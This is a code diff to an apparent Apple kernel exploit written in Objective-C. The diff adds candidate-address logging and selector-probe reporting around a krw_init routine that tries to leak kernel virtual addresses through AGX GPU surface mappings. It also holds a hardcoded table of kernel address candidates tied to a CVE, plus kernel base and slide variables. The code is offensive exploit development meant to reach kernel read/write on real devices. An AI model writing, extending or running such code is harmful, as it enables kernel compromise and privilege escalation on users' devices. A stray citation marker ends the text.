@@ -66,6 +66,12 @@ typedef struct {
     uint64_t addr;
 } observer_addr_candidate_t;
 
+typedef struct {
+    const char *variantName;
+    uint64_t candidateAddr;
+    bool gaValid;
+} candidate_record_t;
+
 static const observer_addr_candidate_t kCandidateAddrs[] = {
     { "COMP_ZLIB_27_2",      "CVE-2026-132470 (UNMAPPED)",  0xFFFFFFF008BCE040ULL },
     { "COMP_ZLIB_27_3",      "CVE-2026-132470 (UNMAPPED)",  0xFFFFFFF008BE52BCULL },
@@ -384,7 +390,7 @@ static NSDictionary *probe_selector_shape_summary(io_connect_t conn) {
 #if OBSERVER_FOCUSED_DIFF_ENABLED
 static NSDictionary *probe_selector_window_readonly(io_connect_t conn, uint32_t maxSel) {
     uint32_t okCnt = 0, badArgCnt = 0, gateCnt = 0, otherCnt = 0;
-    NSMutableArray<NSNumber *> *activeSels = [NSMutableArray array];
+    NSMutableArray<NSDictionary *> *activeSels = [NSMutableArray array];
 
     for (uint32_t sel = 0; sel <= maxSel; sel++) {
         uint64_t scOut[2] = {0};
@@ -395,7 +401,13 @@ static NSDictionary *probe_selector_window_readonly(io_connect_t conn, uint32_t 
                                                scOut, &scCnt, stOut, &stSz);
         if (kr == KERN_SUCCESS) {
             okCnt++;
-            if (activeSels.count < 12) [activeSels addObject:@(sel)];
+            if (activeSels.count < 12) {
+                [activeSels addObject:@{
+                    @"selector": @(sel),
+                    @"inputSize": @0,
+                    @"outputSize": @((unsigned long)stSz)
+                }];
+            }
         } else if (kr == (kern_return_t)0xe00002c2) {
             badArgCnt++;
         } else if (kr == (kern_return_t)0xe00002bc ||
@@ -487,9 +499,22 @@ static void run_focused_selector_and_registry_diff(NSMutableDictionary *reportOb
         for (NSDictionary *tm in svcMap[@"types"] ?: @[]) {
             NSDictionary *sw = tm[@"sel_0_64"];
             if (!sw) continue;
-            [md appendFormat:@"- **%@** (t=%@): ok=%@ bad_arg=%@ gated=%@ other=%@\n",
+
+            NSArray<NSDictionary *> *samples = sw[@"active_sample"] ?: @[];
+            NSMutableArray<NSString *> *sampleParts = [NSMutableArray array];
+            for (NSDictionary *item in samples) {
+                [sampleParts addObject:[NSString stringWithFormat:@"sel=%@(%@/%@)",
+                                        item[@"selector"],
+                                        item[@"inputSize"],
+                                        item[@"outputSize"]]];
+            }
+            NSString *sampleStr = sampleParts.count > 0
+                ? [sampleParts componentsJoinedByString:@", "]
+                : @"-";
+
+            [md appendFormat:@"- **%@** (t=%@): ok=%@ bad_arg=%@ gated=%@ other=%@ active=[%@]\n",
              svcMap[@"service"], tm[@"type"],
-             sw[@"ok"], sw[@"bad_arg"], sw[@"gated"], sw[@"other"]];
+             sw[@"ok"], sw[@"bad_arg"], sw[@"gated"], sw[@"other"], sampleStr];
         }
     }
 
@@ -1514,6 +1539,9 @@ int krw_init(void) {
     int activeVariantMode = 0;
     uint64_t foundKva = 0;
 
+    candidate_record_t records[8];
+    int recordCount = 0;
+
     for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
         surface_variant_t var = variants[i];
         NSString *xml = build_surface_xml_variant(var, activeVariantMode);
@@ -1534,6 +1562,12 @@ int krw_init(void) {
         uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
 
         uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
+        if (cand != 0 && recordCount < 8) {
+            records[recordCount].variantName = var.tag;
+            records[recordCount].candidateAddr = cand;
+            records[recordCount].gaValid = (ga != 0);
+            recordCount++;
+        }
         if (cand != 0 && foundKva == 0) foundKva = cand;
 
         id<MTLBuffer> tmpBuf = nil;
@@ -1569,6 +1603,17 @@ int krw_init(void) {
             run_injected_surface_audit_and_report();
 #endif
             return KRW_SUCCESS;
+        }
+    }
+
+    if (recordCount > 0) {
+        observer_log(@"[Diagnostic] No KVA Leak Found. Candidate Summary:");
+        for (int i = 0; i < recordCount; i++) {
+            observer_log(@"  [%d] Variant: %s | Candidate: 0x%llx | gaValid: %d",
+                         i + 1,
+                         records[i].variantName ? records[i].variantName : "unknown",
+                         (unsigned long long)records[i].candidateAddr,
+                         records[i].gaValid ? 1 : 0);
         }
     }
 
@@ -1635,3 +1680,4 @@ void krw_cleanup(void) {
     gAgxVa = 0; gRawGpuVa = 0; gAgxSpan = 0;
     gKernelBase = 0; gKernelSlide = 0;
 }
+```[cite: 1]
